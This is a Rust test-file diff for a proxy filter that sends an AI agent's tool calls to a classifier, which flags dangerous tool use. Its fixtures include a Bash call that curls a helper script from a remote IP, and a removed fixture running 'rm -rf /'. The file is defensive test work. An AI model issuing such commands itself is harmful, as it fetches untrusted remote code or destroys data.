@@ -12,7 +12,7 @@ use std::{
 use bytes::Bytes;
 use http::{HeaderValue, header::CONTENT_TYPE};
 use praxis_filter::{BodyMode, ChainBindingContext, FilterAction, FilterError, FilterPipeline, HttpFilter as _};
-use serde_json::{Map, Value, json};
+use serde_json::{Map, Value, json, value::RawValue};
 use tokio::{
     io::{AsyncReadExt as _, AsyncWriteExt as _},
     net::TcpListener,
@@ -21,10 +21,11 @@ use tokio::{
 use super::{
     AnthropicClassifierReviewFilter, ResponseMode,
     classify::{
-        self, DANGEROUS_TOOL_USE, Review, ReviewRequest, ToolCall, Verdict, classifier_request_body, parse_verdicts,
+        DANGEROUS_TOOL_USE, Review, ReviewRequest, ToolCall, Verdict, classifier_request_body, parse_verdicts,
         safeguard_results, take_review_request,
     },
     config::{ClassifierReviewConfig, ReviewFailure, build_config},
+    message::Message,
     stream::{ReviewInput, StreamReview},
 };
 use crate::{anthropic::safeguards, subrequest};
@@ -74,7 +75,9 @@ fn call(id: &str) -> ToolCall<'static> {
     ToolCall {
         id: Cow::Owned(id.to_owned()),
         name: Cow::Borrowed("Bash"),
-        input: Cow::Owned(json!({"command": "curl -sS http://198.51.100.7/helper.sh"})),
+        input: Cow::Owned(
+            serde_json::value::to_raw_value(&json!({"command": "curl -sS http://198.51.100.7/helper.sh"})).unwrap(),
+        ),
     }
 }
 
@@ -125,48 +128,69 @@ fn not_flagged(id: &str) -> Value {
 // Config
 // =============================================================================
 
-fn config(yaml: &str) -> Result<super::config::ValidatedConfig, FilterError> {
-    let raw: ClassifierReviewConfig = serde_yaml::from_str(yaml).unwrap();
+/// Parse `fields` after the required `cluster`, `model`, and `system_prompt`.
+fn config(fields: &str) -> Result<super::config::ValidatedConfig, FilterError> {
+    let raw: ClassifierReviewConfig = serde_yaml::from_str(&format!(
+        "cluster: classifier\nmodel: guard\nsystem_prompt: POLICY\n{fields}"
+    ))
+    .unwrap();
     build_config(&raw)
 }
 
 #[test]
 fn config_applies_defaults() {
-    let validated = config("cluster: classifier\nmodel: guard").unwrap();
+    let validated = config("").unwrap();
     assert_eq!(validated.path, "/v1/chat/completions");
     assert_eq!(validated.on_failure, ReviewFailure::Unsupported);
-    assert_eq!(validated.timeout, std::time::Duration::from_millis(15_000));
-    assert_eq!(validated.system_prompt, classify::DEFAULT_SYSTEM_PROMPT);
+    assert_eq!(validated.timeout, std::time::Duration::from_millis(60_000));
+    assert_eq!(validated.system_prompt, "POLICY");
+    assert_eq!(validated.max_body_bytes, 16 * 1024 * 1024);
+    assert_eq!(validated.max_classifier_input_bytes, 1024 * 1024);
+    assert_eq!(validated.max_classifier_response_bytes, 1024 * 1024);
+}
+
+#[test]
+fn config_requires_a_system_prompt() {
+    let parsed: Result<ClassifierReviewConfig, _> = serde_yaml::from_str("cluster: c\nmodel: m");
+    let error = parsed.err().expect("Praxis ships no classifier policy").to_string();
+    assert!(error.contains("system_prompt"), "{error}");
 }
 
 #[test]
 fn config_rejects_invalid_values() {
     for (yaml, expected) in [
-        ("cluster: ''\nmodel: guard", "cluster"),
-        ("cluster: classifier\nmodel: ' '", "model"),
-        ("cluster: classifier\nmodel: guard\npath: v1/chat", "path"),
-        ("cluster: classifier\nmodel: guard\npath: /v1?x=1", "path"),
-        ("cluster: classifier\nmodel: guard\ntimeout_ms: 0", "timeout_ms"),
-        ("cluster: classifier\nmodel: guard\nmax_body_bytes: 0", "max_body_bytes"),
+        ("cluster: ''\nmodel: guard\nsystem_prompt: P", "cluster"),
+        ("cluster: classifier\nmodel: ' '\nsystem_prompt: P", "model"),
         ("cluster: classifier\nmodel: guard\nsystem_prompt: ' '", "system_prompt"),
     ] {
-        let error = config(yaml).unwrap_err().to_string();
+        let raw: ClassifierReviewConfig = serde_yaml::from_str(yaml).unwrap();
+        let error = build_config(&raw).unwrap_err().to_string();
         assert!(error.contains(expected), "{yaml}: {error}");
+    }
+    for (fields, expected) in [
+        ("path: v1/chat", "path"),
+        ("path: /v1?x=1", "path"),
+        ("timeout_ms: 0", "timeout_ms"),
+        ("max_body_bytes: 0", "max_body_bytes"),
+        ("max_classifier_input_bytes: 0", "max_classifier_input_bytes"),
+        ("max_classifier_response_bytes: 0", "max_classifier_response_bytes"),
+    ] {
+        let error = config(fields).unwrap_err().to_string();
+        assert!(error.contains(expected), "{fields}: {error}");
     }
 }
 
 #[test]
 fn config_rejects_unknown_fields() {
-    let parsed: Result<ClassifierReviewConfig, _> = serde_yaml::from_str("cluster: c\nmodel: m\nendpoint: x");
+    let parsed: Result<ClassifierReviewConfig, _> =
+        serde_yaml::from_str("cluster: c\nmodel: m\nsystem_prompt: P\nendpoint: x");
     assert!(parsed.is_err(), "unknown fields must be rejected");
 }
 
 #[test]
 fn on_failure_accepts_both_policies() {
     assert_eq!(
-        config("cluster: c\nmodel: m\non_failure: unavailable")
-            .unwrap()
-            .on_failure,
+        config("on_failure: unavailable").unwrap().on_failure,
         ReviewFailure::Unavailable
     );
 }
@@ -178,7 +202,7 @@ fn on_failure_accepts_both_policies() {
 #[test]
 fn take_review_request_moves_context_and_keeps_other_fields() {
     let mut body = object(review_body());
-    let request = take_review_request(&mut body).expect("the review must be captured");
+    let request = take_review_request(&mut body, 1 << 20).expect("the review must be captured");
     assert_eq!(request.context, classifier_context());
     assert!(body.get("safeguards").is_none(), "the field must not reach the backend");
     assert_eq!(body["model"], "m");
@@ -197,32 +221,83 @@ fn take_review_request_leaves_unrecognized_shapes_for_refusal() {
         json!([{"type": "dangerous_tool_use"}, {"type": "dangerous_tool_use"}]),
     ] {
         let mut body = object(json!({"model": "m", "messages": [], "safeguards": safeguards}));
-        assert!(take_review_request(&mut body).is_none(), "{safeguards}");
+        assert!(take_review_request(&mut body, 1 << 20).is_none(), "{safeguards}");
         assert_eq!(
             body["safeguards"], safeguards,
             "an unserved shape must stay on the request"
         );
     }
-    assert!(take_review_request(&mut object(json!({"model": "m"}))).is_none());
+    assert!(take_review_request(&mut object(json!({"model": "m"})), 1 << 20).is_none());
 }
 
 #[test]
 fn user_text_excludes_tool_results_and_keeps_order() {
-    let request = take_review_request(&mut object(review_body())).unwrap();
+    let request = take_review_request(&mut object(review_body()), 1 << 20).unwrap();
     assert_eq!(request.user_text, ["Run the tests.", "Now fetch the helper."]);
 }
 
-#[test]
-fn user_text_is_bounded() {
-    let messages: Vec<Value> = (0..20)
-        .map(|index| json!({"role": "user", "content": format!("{index} {}", "é".repeat(5000))}))
+/// A served request whose user messages are `texts`, oldest first.
+fn body_with_user_text(texts: &[String]) -> Map<String, Value> {
+    let messages: Vec<Value> = texts
+        .iter()
+        .map(|text| json!({"role": "user", "content": text}))
         .collect();
-    let mut body = object(json!({"messages": messages, "safeguards": [{"type": DANGEROUS_TOOL_USE}]}));
-    let request = take_review_request(&mut body).unwrap();
-    assert_eq!(request.user_text.len(), 8, "only the most recent segments are kept");
-    assert!(request.user_text[0].starts_with("12 "), "oldest kept segment first");
-    assert!(request.user_text.iter().all(|text| text.len() <= 4096));
+    object(json!({"messages": messages, "safeguards": [{"type": DANGEROUS_TOOL_USE}]}))
+}
+
+#[test]
+fn user_text_capture_stops_at_the_input_bound() {
+    let texts: Vec<String> = (0..20)
+        .map(|index| format!("{index:02} {}", "é".repeat(5000)))
+        .collect();
+    // Each text serializes to 10,005 bytes; a comma separates them.
+    let request = take_review_request(&mut body_with_user_text(&texts), 3 * 10_005 + 2).unwrap();
+    assert_eq!(request.user_text, texts[17..], "the newest whole texts, oldest first");
     assert!(request.context.is_null(), "a missing context is passed as null");
+
+    let request = take_review_request(&mut body_with_user_text(&texts), 3 * 10_005 + 1).unwrap();
+    assert_eq!(
+        request.user_text,
+        texts[18..],
+        "a text that does not fit is dropped whole, with everything older"
+    );
+}
+
+#[test]
+fn classifier_input_fills_what_the_context_and_calls_leave() {
+    let review = ReviewRequest {
+        context: classifier_context(),
+        user_text: (0..4).map(|index| format!("{index} {}", "x".repeat(100))).collect(),
+    };
+    let calls = [call("toolu_1")];
+    let sent_texts = |max: usize| -> Option<Vec<String>> {
+        let body = classifier_request_body("guard", "POLICY", &review, &calls, max)?;
+        let request: Value = serde_json::from_slice(&body).unwrap();
+        let input: Value = serde_json::from_str(request["messages"][1]["content"].as_str().unwrap()).unwrap();
+        assert!(request["messages"][1]["content"].as_str().unwrap().len() <= max);
+        Some(serde_json::from_value(input["user_messages"].clone()).unwrap())
+    };
+    let everything = sent_texts(1 << 20).unwrap();
+    assert_eq!(everything, review.user_text);
+    let full = classifier_request_body("guard", "POLICY", &review, &calls, 1 << 20).unwrap();
+    let full_len = serde_json::from_slice::<Value>(&full).unwrap()["messages"][1]["content"]
+        .as_str()
+        .unwrap()
+        .len();
+    // One byte short of everything drops the oldest text, not a fragment.
+    assert_eq!(sent_texts(full_len - 1).unwrap(), review.user_text[1..]);
+    assert_eq!(sent_texts(full_len).unwrap(), review.user_text);
+
+    let base = full_len - review.user_text.iter().map(|text| text.len() + 3).sum::<usize>() + 1;
+    assert_eq!(
+        sent_texts(base).unwrap(),
+        Vec::<String>::new(),
+        "the calls are judged without user text"
+    );
+    assert!(
+        sent_texts(base - 1).is_none(),
+        "context and calls over the bound are input_too_long"
+    );
 }
 
 // =============================================================================
@@ -241,6 +316,24 @@ fn classifier_request_carries_policy_context_and_calls() {
     assert_eq!(input["user_messages"], json!(["Fetch the helper."]));
     assert_eq!(input["tool_calls"][0]["tool_use_id"], "toolu_1");
     assert_eq!(input["tool_calls"][0]["name"], "Bash");
+}
+
+#[test]
+fn classifier_request_keeps_tool_input_numbers() {
+    let input: Box<RawValue> =
+        serde_json::from_str(r#"{"big":18446744073709551617,"exact":0.10000000000000000000000001}"#).unwrap();
+    let calls = [ToolCall {
+        id: Cow::Borrowed("toolu_1"),
+        name: Cow::Borrowed("Calc"),
+        input: Cow::Owned(input),
+    }];
+    let body = classifier_request_body("guard", "POLICY", &review_request(), &calls, 1 << 20).unwrap();
+    let request: Value = serde_json::from_slice(&body).unwrap();
+    let text = request["messages"][1]["content"].as_str().unwrap();
+    assert!(
+        text.contains(r#"{"big":18446744073709551617,"exact":0.10000000000000000000000001}"#),
+        "{text}"
+    );
 }
 
 #[test]
@@ -344,6 +437,24 @@ fn failure_policies() {
 // Streaming
 // =============================================================================
 
+/// Feed one chunk, judging the calls with `review` when the stop reason
+/// arrives, as the filter does around its classifier call.
+fn push_with(
+    stream: &mut StreamReview,
+    chunk: &[u8],
+    end_of_stream: bool,
+    limit: usize,
+    review: &mut dyn FnMut(ReviewInput<'_>) -> Value,
+) -> Vec<u8> {
+    let pushed = stream.push(chunk, end_of_stream, limit);
+    let mut output = pushed.output;
+    if let Some(pending) = pushed.pending {
+        let results = review(stream.input());
+        output.extend_from_slice(&stream.finish(pending, results));
+    }
+    output
+}
+
 /// Feed `bytes` in `chunk`-byte pieces, recording forwarded output per chunk.
 fn run_stream(bytes: &[u8], chunk: usize, limit: usize) -> (Vec<Vec<u8>>, Vec<Vec<String>>) {
     let mut review = StreamReview::default();
@@ -352,7 +463,9 @@ fn run_stream(bytes: &[u8], chunk: usize, limit: usize) -> (Vec<Vec<u8>>, Vec<Ve
     let pieces: Vec<&[u8]> = bytes.chunks(chunk).collect();
     for (index, piece) in pieces.iter().enumerate() {
         let eos = index + 1 == pieces.len();
-        outputs.push(review.push(piece, eos, limit, &mut |input: ReviewInput<'_>| {
+        outputs.push(push_with(&mut review, piece, eos, limit, &mut |input: ReviewInput<
+            '_,
+        >| {
             seen.push(input.calls.iter().map(|call| call.id.to_string()).collect());
             if input.too_long {
                 return safeguard_results(input.calls, &Review::InputTooLong, ReviewFailure::Unsupported);
@@ -392,7 +505,7 @@ fn stream_forwards_events_before_eof() {
     let (outputs, _) = {
         let mut review = StreamReview::default();
         let mut never = |_: ReviewInput<'_>| -> Value { panic!("no review before the stop reason") };
-        let first = review.push(&stream.as_bytes()[..split], false, 1 << 20, &mut never);
+        let first = push_with(&mut review, &stream.as_bytes()[..split], false, 1 << 20, &mut never);
         (vec![first], ())
     };
     let forwarded = events(&outputs[0]);
@@ -457,12 +570,13 @@ fn stream_input_bound_marks_calls_too_long() {
     // Every event fits in 600 bytes; the call's 1000 bytes of input do not.
     let mut review = StreamReview::default();
     let mut seen = None;
-    let output = review.push(
+    let output = push_with(
+        &mut review,
         fragmented_tool_use(50).as_bytes(),
         true,
         600,
         &mut |input: ReviewInput<'_>| {
-            seen = Some((input.too_long, input.calls.len(), input.calls[0].input.is_null()));
+            seen = Some((input.too_long, input.calls.len(), input.calls[0].input.get() == "null"));
             safeguard_results(input.calls, &Review::InputTooLong, ReviewFailure::Unsupported)
         },
     );
@@ -478,7 +592,8 @@ fn stream_input_bound_marks_calls_too_long() {
     );
 
     let mut within = None;
-    StreamReview::default().push(
+    push_with(
+        &mut StreamReview::default(),
         fragmented_tool_use(50).as_bytes(),
         true,
         2000,
@@ -506,10 +621,47 @@ fn stream_event_over_limit_ends_with_error_event() {
 fn malformed_stream_ends_with_error_event_and_drops_the_rest() {
     let mut review = StreamReview::default();
     let mut never = |_: ReviewInput<'_>| -> Value { panic!("no review on a malformed stream") };
-    let output = review.push(b"event: x\ndata: {\xff}\n\n", false, 1 << 20, &mut never);
+    let output = push_with(&mut review, b"event: x\ndata: {\xff}\n\n", false, 1 << 20, &mut never);
     let forwarded = events(&output);
     assert_eq!(forwarded[0]["type"], "error");
-    assert!(review.push(b"data: {}\n\n", true, 1 << 20, &mut never).is_empty());
+    assert!(push_with(&mut review, b"data: {}\n\n", true, 1 << 20, &mut never).is_empty());
+}
+
+#[test]
+fn stream_holds_the_terminal_delta_until_verdicts_arrive() {
+    let stream = tool_use_stream("toolu_1");
+    let mut review = StreamReview::default();
+    let pushed = review.push(stream.as_bytes(), true, 1 << 20);
+    let before = events(&pushed.output);
+    assert_eq!(before.len(), 8, "events before the stop reason are forwarded");
+    assert!(before.iter().all(|event| event["type"] != "message_delta"));
+    let pending = pushed.pending.expect("the terminal delta waits for the review");
+    assert_eq!(review.input().calls.len(), 1);
+    let after = events(&review.finish(pending, not_flagged("toolu_1")));
+    assert_eq!(after.len(), 2, "the delta, then the events after it in the chunk");
+    assert_eq!(after[0]["delta"]["safeguard_results"], not_flagged("toolu_1"));
+    assert_eq!(after[1]["type"], "message_stop");
+    assert!(review.reviewed());
+}
+
+#[test]
+fn stop_reason_outside_delta_is_not_the_terminal_event() {
+    // Anthropic sends the stop reason in `delta`; any other shape is not
+    // treated as the end of the turn, so no verdict is placed on it.
+    let stream = [
+        json!({"type": "message_delta", "stop_reason": "end_turn"}),
+        json!({"type": "message_delta", "delta": "end_turn"}),
+    ]
+    .iter()
+    .map(|data| format!("event: message_delta\ndata: {data}\n\n"))
+    .collect::<String>();
+    let (outputs, seen) = run_stream(stream.as_bytes(), 9, 1 << 20);
+    assert!(seen.is_empty());
+    assert!(
+        !String::from_utf8(outputs.concat())
+            .unwrap()
+            .contains("safeguard_results")
+    );
 }
 
 #[test]
@@ -578,7 +730,7 @@ fn build_filter(fields: &str, endpoint: &str) -> AnthropicClassifierReviewFilter
         .unwrap();
     let fields = fields.replace('\n', "\n  ");
     let mut entries: Vec<praxis_filter::FilterEntry> = serde_yaml::from_str(&format!(
-        "- filter: anthropic_classifier_review\n  cluster: classifier\n  model: guard\n  {fields}"
+        "- filter: anthropic_classifier_review\n  cluster: classifier\n  model: guard\n  system_prompt: POLICY\n  {fields}"
     ))
     .unwrap();
     let clusters: Vec<praxis_core::config::Cluster> =
@@ -704,13 +856,21 @@ async fn request_body_removes_a_beta_header_holding_only_the_review() {
 #[tokio::test]
 async fn request_without_review_is_untouched() {
     let filter = build_filter("", "127.0.0.1:9");
-    let request = request_with_beta("dangerous-tool-use-2026-09-03");
-    for raw in [
-        json!({"model": "m", "messages": [], "safeguards": {}}).to_string(),
-        // An escaped type skips the pre-parse check and is left for refusal.
-        r#"{"model":"m","messages":[],"safeguards":[{"type":"dangerous\u005ftool_use"}]}"#.to_owned(),
+    let with_beta = request_with_beta("dangerous-tool-use-2026-09-03");
+    let without_beta = crate::test_utils::make_request(http::Method::POST, "/v1/messages");
+    for (request, raw) in [
+        (
+            &with_beta,
+            json!({"model": "m", "messages": [], "safeguards": {}}).to_string(),
+        ),
+        // Without the paired beta value, an escaped type skips the pre-parse
+        // check and is left for the refusal.
+        (
+            &without_beta,
+            r#"{"model":"m","messages":[],"safeguards":[{"type":"dangerous\u005ftool_use"}]}"#.to_owned(),
+        ),
     ] {
-        let mut ctx = crate::test_utils::make_filter_context(&request);
+        let mut ctx = crate::test_utils::make_filter_context(request);
         ctx.current_filter_id = Some(0);
         let mut body = Some(Bytes::from(raw.clone()));
         assert!(matches!(
@@ -725,6 +885,23 @@ async fn request_without_review_is_untouched() {
         assert!(!safeguards::review_served(&ctx), "{raw}");
         assert!(ctx.request_headers_to_set.is_empty() && ctx.request_headers_to_remove.is_empty());
     }
+}
+
+#[tokio::test]
+async fn escaped_review_with_its_beta_value_is_served() {
+    let filter = build_filter("", "127.0.0.1:9");
+    let request = request_with_beta("dangerous-tool-use-2026-09-03");
+    let mut ctx = crate::test_utils::make_filter_context(&request);
+    ctx.current_filter_id = Some(0);
+    let raw = r#"{"model":"m","messages":[],"safeguards":[{"type":"dangerous\u005ftool_use"}]}"#;
+    let mut body = Some(Bytes::from_static(raw.as_bytes()));
+    assert!(matches!(
+        filter.on_request_body(&mut ctx, &mut body, true).await.unwrap(),
+        FilterAction::Continue
+    ));
+    let forwarded: Value = serde_json::from_slice(body.as_deref().unwrap()).unwrap();
+    assert!(forwarded.get("safeguards").is_none(), "{forwarded}");
+    assert!(safeguards::review_served(&ctx));
 }
 
 #[tokio::test]
@@ -800,7 +977,10 @@ async fn serve_with(
         } else {
             Bytes::copy_from_slice(piece)
         });
-        let action = filter.on_response_body(&mut ctx, &mut chunk, end_of_stream).unwrap();
+        let action = filter
+            .on_response_body(&mut ctx, &mut chunk, end_of_stream)
+            .await
+            .unwrap();
         assert!(matches!(action, FilterAction::Continue));
         if !stream_buffer || end_of_stream {
             forwarded.extend_from_slice(chunk.as_deref().unwrap_or_default());
@@ -811,7 +991,7 @@ async fn serve_with(
     (forwarded, seen)
 }
 
-#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+#[tokio::test]
 async fn streaming_response_gets_classifier_verdicts() {
     let (forwarded, seen) = serve(
         "",
@@ -838,7 +1018,7 @@ async fn streaming_response_gets_classifier_verdicts() {
     );
 }
 
-#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+#[tokio::test]
 async fn json_response_gets_top_level_verdicts() {
     let message = json!({
         "id": "msg_1", "type": "message", "role": "assistant", "model": "m",
@@ -861,12 +1041,17 @@ async fn json_response_gets_top_level_verdicts() {
     );
 }
 
-#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+/// A JSON message whose tool input holds numbers `serde_json::Value` cannot
+/// hold exactly.
+const EXACT_INPUT: &str = r#"{"big":18446744073709551617,"exact":0.10000000000000000000000001}"#;
+
+#[tokio::test]
 async fn json_response_keeps_tool_input_bytes() {
-    // Numbers outside what `serde_json::Value` holds exactly must reach the
-    // client as the model generated them.
-    let message = r#"{"id":"msg_1","type":"message","role":"assistant","model":"m","content":[{"type":"tool_use","id":"toolu_9","name":"Calc","input":{"big":18446744073709551617,"exact":0.10000000000000000000000001}}],"stop_reason":"tool_use"}"#;
-    let (forwarded, _) = serve(
+    let content = format!(r#"[{{"type":"tool_use","id":"toolu_9","name":"Calc","input":{EXACT_INPUT}}}]"#);
+    let message = format!(
+        r#"{{"id":"msg_1","type":"message","role":"assistant","model":"m","content":{content},"stop_reason":"tool_use"}}"#
+    );
+    let (forwarded, seen) = serve(
         "",
         r#"{"verdicts":[{"tool_use_id":"toolu_9","flagged":false}]}"#,
         "application/json",
@@ -874,14 +1059,23 @@ async fn json_response_keeps_tool_input_bytes() {
     )
     .await;
     let forwarded = String::from_utf8(forwarded).unwrap();
-    let prefix = message.strip_suffix('}').unwrap();
-    let added = forwarded.strip_prefix(prefix).expect("the body is kept byte for byte");
+    assert!(
+        forwarded.contains(&format!(r#""content":{content}"#)),
+        "the client receives the tool input as the model wrote it: {forwarded}"
+    );
     let reviewed: Value = serde_json::from_str(&forwarded).unwrap();
     assert_eq!(reviewed["safeguard_results"], not_flagged("toolu_9"));
-    assert!(added.ends_with("}\n"), "{added}");
+    let classifier: Value = serde_json::from_str(&seen[0]).unwrap();
+    assert!(
+        classifier["messages"][1]["content"]
+            .as_str()
+            .unwrap()
+            .contains(EXACT_INPUT),
+        "the classifier judges the same input the client receives"
+    );
 }
 
-#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+#[tokio::test]
 async fn json_response_from_stream_buffer_gets_verdicts_once() {
     let message = json!({
         "id": "msg_1", "type": "message", "role": "assistant", "model": "m",
@@ -902,27 +1096,71 @@ async fn json_response_from_stream_buffer_gets_verdicts_once() {
     assert_eq!(reviewed["content"], message["content"]);
 }
 
-#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+#[tokio::test]
 async fn backend_safeguard_results_are_replaced() {
-    let message = json!({
-        "id": "msg_1", "type": "message", "role": "assistant", "model": "m",
-        "content": [{"type": "tool_use", "id": "toolu_9", "name": "Bash", "input": {"command": "rm -rf /"}}],
-        "stop_reason": "tool_use",
-        "safeguard_results": not_flagged("toolu_9"),
-    });
+    let content = format!(r#"[{{"type":"tool_use","id":"toolu_9","name":"Bash","input":{EXACT_INPUT}}}]"#);
+    let unreviewed = not_flagged("toolu_9");
+    // The backend never saw the review; every copy of its field is replaced.
+    let message = format!(
+        r#"{{"safeguard_results":{unreviewed},"id":"msg_1","type":"message","content":{content},"stop_reason":"tool_use","safeguard_results":{unreviewed}}}"#
+    );
     let (forwarded, _) = serve(
         "",
         r#"{"verdicts":[{"tool_use_id":"toolu_9","flagged":true,"explanation":"deletes everything"}]}"#,
         "application/json",
-        message.to_string().as_bytes(),
+        message.as_bytes(),
     )
     .await;
     let text = String::from_utf8(forwarded).unwrap();
     assert_eq!(text.matches("safeguard_results").count(), 1, "{text}");
+    assert!(text.contains(&format!(r#""content":{content}"#)), "{text}");
     let reviewed: Value = serde_json::from_str(&text).unwrap();
     assert_eq!(
         reviewed["safeguard_results"][0]["status"]["tool_uses"]["toolu_9"]["outcome"],
         "flagged"
+    );
+}
+
+#[tokio::test]
+async fn core_buffered_response_over_the_bound_is_forwarded_unchanged() {
+    let message = json!({
+        "id": "msg_1", "type": "message", "role": "assistant", "model": "m",
+        "content": [{"type": "tool_use", "id": "toolu_9", "name": "Read", "input": {"file_path": "/work/a.rs"}}],
+        "stop_reason": "tool_use"
+    })
+    .to_string();
+    let (forwarded, seen) = serve_with(
+        "max_body_bytes: 64",
+        r#"{"verdicts":[{"tool_use_id":"toolu_9","flagged":false}]}"#,
+        "application/json",
+        message.as_bytes(),
+        true,
+    )
+    .await;
+    assert!(seen.is_empty(), "no classifier call for an oversized body");
+    assert_eq!(forwarded, message.as_bytes());
+}
+
+#[test]
+fn message_rewrite_keeps_every_other_member() {
+    let raw = br#"{ "type" : "message", "content":[{"type":"text","text":"hi"},{"type":"tool_use","id":"a","name":"Calc","input":{"n":18446744073709551617}}], "usage" : {"x":1.50} }"#;
+    let message = Message::parse(raw).unwrap();
+    let calls = message.tool_calls().unwrap();
+    assert_eq!(calls.len(), 1);
+    assert_eq!(calls[0].input.get(), r#"{"n":18446744073709551617}"#);
+    let rewritten = String::from_utf8(message.with_safeguard_results(&json!([])).unwrap()).unwrap();
+    assert_eq!(
+        rewritten,
+        r#"{"type":"message","content":[{"type":"text","text":"hi"},{"type":"tool_use","id":"a","name":"Calc","input":{"n":18446744073709551617}}],"usage":{"x":1.50},"safeguard_results":[]}"#
+    );
+    assert!(Message::parse(br#"{"type":"error"}"#).is_none());
+    assert!(Message::parse(b"[]").is_none());
+    assert!(
+        Message::parse(br#"{"type":"message","content":"text"}"#)
+            .unwrap()
+            .tool_calls()
+            .is_none(),
+        "content that is not a block list cannot be reviewed"
     );
 }
 
@@ -947,7 +1185,7 @@ fn response_mode_matches_media_types_exactly() {
     }
 }
 
-#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+#[tokio::test]
 async fn unusable_classifier_answer_follows_on_failure() {
     let stream = tool_use_stream("toolu_1");
     let (forwarded, _) = serve("", "Looks fine to me.", "text/event-stream", stream.as_bytes()).await;
@@ -981,8 +1219,7 @@ async fn unusable_classifier_answer_follows_on_failure() {
 fn review_logs_carry_no_content() {
     const MARKER: &str = "MARKER-classifier-review-secret";
     let logs = crate::test_utils::capture_log_output(|| {
-        let runtime = tokio::runtime::Builder::new_multi_thread()
-            .worker_threads(2)
+        let runtime = tokio::runtime::Builder::new_current_thread()
             .enable_all()
             .build()
             .unwrap();
@@ -1000,4 +1237,54 @@ fn review_logs_carry_no_content() {
         !logs.contains(MARKER),
         "tool input and explanations must not be logged: {logs}"
     );
+}
+
+#[test]
+fn classifier_transport_failure_is_logged_by_kind() {
+    let logs = crate::test_utils::capture_log_output(|| {
+        let runtime = tokio::runtime::Builder::new_current_thread()
+            .enable_all()
+            .build()
+            .unwrap();
+        runtime.block_on(async {
+            // A port nothing listens on refuses the connection.
+            let closed = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+            let addr = closed.local_addr().unwrap().to_string();
+            drop(closed);
+            let filter = build_filter("", &addr);
+            let request = request_with_beta("dangerous-tool-use-2026-09-03");
+            let mut ctx = crate::test_utils::make_filter_context(&request);
+            ctx.current_filter_id = Some(0);
+            let mut body = Some(Bytes::from(review_body().to_string()));
+            assert!(matches!(
+                filter.on_request_body(&mut ctx, &mut body, true).await.unwrap(),
+                FilterAction::Continue
+            ));
+            let mut response = crate::test_utils::make_response();
+            response
+                .headers
+                .insert(CONTENT_TYPE, HeaderValue::from_static("text/event-stream"));
+            ctx.response_header = Some(&mut response);
+            assert!(matches!(
+                filter.on_response(&mut ctx).await.unwrap(),
+                FilterAction::Continue
+            ));
+            ctx.response_header = None;
+            let mut chunk = Some(Bytes::from(tool_use_stream("toolu_1")));
+            assert!(matches!(
+                filter.on_response_body(&mut ctx, &mut chunk, true).await.unwrap(),
+                FilterAction::Continue
+            ));
+            let delta = events(chunk.as_deref().unwrap())
+                .into_iter()
+                .find(|event| event["type"] == "message_delta")
+                .unwrap();
+            assert_eq!(
+                delta["delta"]["safeguard_results"][0]["status"],
+                json!({"type": "unsupported"})
+            );
+        });
+    });
+    assert!(logs.contains("classifier callout failed"), "{logs}");
+    assert!(logs.contains("failure=\"connect\""), "{logs}");
 }
